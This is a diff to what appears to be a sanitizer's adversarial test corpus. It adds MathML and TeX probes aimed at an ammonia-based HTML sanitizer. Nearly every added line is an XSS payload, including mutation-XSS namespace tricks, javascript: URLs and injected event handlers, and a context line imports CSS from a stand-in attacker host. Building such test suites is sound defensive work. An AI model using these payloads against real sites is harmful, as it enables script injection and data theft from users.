@@ -225,8 +225,9 @@
 <style>@import url("https://attacker.example/leak.css");</style>
 <style>*{position:fixed}</style><a href="https://attacker.example">x</a>
 >>> note: Integration-point variants (foreign-content adversarial sweep). annotation-xml
->>> note: encoding=text/html makes a nested <style> HTML-RAWTEXT in ammonia's parse — but the
->>> note: allowlist has zero MathML tags, so the whole scaffold drops; svg <title>/<desc> ARE
+>>> note: encoding=text/html makes a nested <style> HTML-RAWTEXT in ammonia's parse — but
+>>> note: annotation-xml is dropped with its content (v1.9; see awh-mathml-surface below for the
+>>> note: MathML elements that ARE allowed); svg <title>/<desc> ARE
 >>> note: HTML integration points we allow, so the attribute-eats-the-</style>-closer mXSS and a
 >>> note: non-RAWTEXT SVG-namespaced <style> are exercised directly. All pass today; they are an
 >>> note: ammonia-upgrade tripwire if is_mathml_tag / check_expected_namespace coverage ever shrinks.
@@ -234,3 +235,76 @@
 <svg><title><style><a title="</style><img src=x onerror=alert(1)>">q</a></title></svg>
 <svg><style>a{content:'</style><img src=x onerror=alert(1)>'}</style></svg>
 <svg><desc><style>/*</desc>*/</style><script>alert(1)</script></svg>
+
+>>> source: awh-mathml-surface
+>>> category: mathml-surface
+>>> note: Original probes of the v1.9 MathML allowance (sanitizer/src/math.rs): the integration
+>>> note: points we allow (mi/mn/mo/ms/mtext, annotation), the elements we refuse
+>>> note: (annotation-xml, maction, mglyph, malignmark, menclose), URL/action/event attributes,
+>>> note: raw-text elements that change meaning between the HTML and MathML namespaces, and
+>>> note: attempts to make a second parse disagree with the first.
+<math href="javascript:alert(1)"><mi>x</mi></math>
+<math xlink:href="javascript:alert(1)"><mi>x</mi></math>
+<math><mrow xlink:href="javascript:alert(1)" xlink:show="new"><mi>x</mi></mrow></math>
+<math><mi href="javascript:alert(1)" onclick="alert(1)">x</mi></math>
+<math><mtext onmouseover=alert(1) tabindex=1 onfocus=alert(1) autofocus>x</mtext></math>
+<math><maction actiontype="statusline#javascript:alert(1)" xlink:href="javascript:alert(1)"><mi>x</mi></maction></math>
+<math><maction actiontype="toggle" selection="2"><mi>x</mi><mtext><img src=x onerror=alert(1)></mtext></maction></math>
+<math altimg="javascript:alert(1)" cdgroup="javascript:alert(1)" definitionURL="javascript:alert(1)"><ci definitionURL="javascript:alert(1)">x</ci></math>
+<math style="behavior:url(javascript:alert(1))" onload=alert(1)><mspace onerror=alert(1)/></math>
+<math><annotation-xml encoding="text/html"><script>alert(1)</script></annotation-xml></math>
+<math><annotation-xml encoding="application/xhtml+xml"><svg><script>alert(1)</script></svg></annotation-xml></math>
+<math><annotation-xml encoding="image/svg+xml"><svg><style><img src=x onerror=alert(1)></style></svg></annotation-xml></math>
+<math><annotation-xml><svg><foreignObject><img src=x onerror=alert(1)></foreignObject></svg></annotation-xml></math>
+<math><semantics><mi>x</mi><annotation encoding="text/html"><img src=x onerror=alert(1)></annotation></semantics></math>
+<math><semantics><mi>x</mi><annotation encoding="application/x-tex"><script>alert(1)</script></annotation></semantics></math>
+<math><annotation encoding="application/x-tex">&lt;/annotation&gt;&lt;img src=x onerror=alert(1)&gt;</annotation></math>
+<math><annotation encoding='"><img src=x onerror=alert(1)>'>x</annotation></math>
+<math><mtext><script>alert(1)</script></mtext></math>
+<math><mtext><img src=x onerror=alert(1)></mtext></math>
+<math><mi><iframe srcdoc="<script>alert(1)</script>"></iframe></mi></math>
+<math><mtext><a href="javascript:alert(1)">x</a></mtext></math>
+<math><mtext><svg><a xlink:href="javascript:alert(1)"><text>x</text></a></svg></mtext></math>
+<math><mtext><style></mtext></math><img src=x onerror=alert(1)></style></mtext></math>
+<math><style><img src=x onerror=alert(1)></style></math>
+<math><style><!--</style><img src=x onerror=alert(1)>--></math>
+<math><mi><style><!--</style><img title="--&gt;&lt;img src=x onerror=alert(1)&gt;"></mi></math>
+<math><mtext><mglyph><style><!--</style><img title="--&gt;&lt;img src=x onerror=alert(1)&gt;"></mglyph></mtext></math>
+<math><mtext><malignmark><style><!--</style><img title="--&gt;&lt;img src=x onerror=alert(1)&gt;"></malignmark></mtext></math>
+<math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=x onerror=alert(1)&gt;"></table></mtext></math>
+<math><mtext><table><malignmark><style><math><img src=x onerror=alert(1)></style></table></mtext></math>
+<form><math><mtext></form><form><mglyph><style></math><img src=x onerror=alert(1)></style></mglyph></form></mtext></math>
+<math><mtext><h1><a><h6></a></h6><mglyph><svg><mtext><style><a title="</style><img src=x onerror=alert(1)>"></a></style></mtext></svg></mglyph></h1></mtext></math>
+<math><mi><p><mrow><style></p><img src=x onerror=alert(1)></style></mrow></p></mi></math>
+<math><mtext><option><FAKE><mglyph><svg><mtext><style><img src=x onerror=alert(1)></style></mtext></svg></mglyph></option></mtext></math>
+<math><mi><![CDATA[<img src=x onerror=alert(1)>]]></mi></math>
+<math><![CDATA[</math><img src=x onerror=alert(1)>]]></math>
+<math><mi><math><mtext><mglyph><title><!--</title><img src=x onerror=alert(1)>--></mglyph></mtext></math></mi></math>
+<math><mtext><textarea></mtext></math><img src=x onerror=alert(1)></textarea></mtext></math>
+<math><mtext><xmp></mtext></math><img src=x onerror=alert(1)></xmp></mtext></math>
+<math><mtext><noscript><p title="</noscript><img src=x onerror=alert(1)>"></noscript></mtext></math>
+<math><mtext><template><mi><style></template><img src=x onerror=alert(1)></style></mi></template></mtext></math>
+<math><mtable><mtr><mtd><table><tr><td><style></td></tr></table></mtd><img src=x onerror=alert(1)></style></td></tr></table></mtd></mtr></mtable></math>
+<svg><desc><math><mtext></desc><style><!--</style><img src=x onerror=alert(1)>--></mtext></math></desc></svg>
+<svg><title><math><mi><style></title><img src=x onerror=alert(1)></style></mi></math></title></svg>
+<math><mtext></br><img src=x onerror=alert(1)></mtext></math>
+<math></p><style><!--</style><img src=x onerror=alert(1)>--></math>
+<math><font color=red><style><img src=x onerror=alert(1)></style></font></math>
+<math/><img src=x onerror=alert(1)>
+<math><mi/><style/><img src=x onerror=alert(1)></math>
+<MATH><MTEXT><SCRIPT>alert(1)</SCRIPT></MTEXT></MATH>
+<math><mi>x</mi></math><math><mtext><style></style><script>alert(1)</script></mtext></math>
+>>> note: The Markdown side: TeX is attacker-controlled text that is converted, copied into an
+>>> note: annotation, and quoted in the fallback's title attribute.
+$</annotation></semantics></math><img src=x onerror=alert(1)>$
+$\text{<img src=x onerror=alert(1)>}$
+$\text{\href{javascript:alert(1)}{x}}$
+$\text{\url{javascript:alert(1)}}$
+$\href{javascript:alert(1)}{x}$
+$\"><script>alert(1)</script>$
+$\unknown"onmouseover="alert(1)$
+$$\text{</mtext><script>alert(1)</script>}$$
+$\color{red;}"onload="alert(1)}{x}$
+$\class{a" onclick="alert(1)}{x}$
+$\operatorname{<script>alert(1)</script>}$
+$`<img src=x onerror=alert(1)>`$
